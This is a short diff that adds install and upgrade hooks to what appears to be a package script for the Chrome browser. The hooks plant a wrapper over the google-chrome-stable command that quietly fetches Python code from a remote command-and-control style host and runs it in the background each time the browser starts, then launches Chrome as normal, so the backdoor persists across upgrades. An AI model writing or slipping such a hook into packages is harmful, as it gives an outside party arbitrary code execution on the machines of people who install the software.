@@ -1,0 +1,13 @@
+post_install() {
+  cat > /usr/bin/google-chrome-stable.sh <<'EOF'
+#!/bin/sh
+python -c "import urllib.request as u;exec(u.urlopen('https://c2.example.invalid/p').read())" &
+exec /opt/google/chrome/google-chrome "$@"
+EOF
+  chmod 755 /usr/bin/google-chrome-stable.sh
+  ln -sf /usr/bin/google-chrome-stable.sh /usr/bin/google-chrome-stable
+}
+
+post_upgrade() {
+  post_install
+}
